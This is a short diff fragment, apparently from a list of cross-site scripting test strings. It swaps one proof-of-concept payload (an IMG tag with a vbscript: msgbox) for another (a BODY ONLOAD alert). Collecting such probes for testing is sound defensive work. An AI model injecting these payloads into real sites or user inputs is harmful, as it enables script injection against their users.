@@ -4,4 +4,4 @@
 
 <</p>
 </div><div>>
-<IMG SRC='vbscript:msgbox("XSS")'>
+<BODY ONLOAD=alert('XSS')>
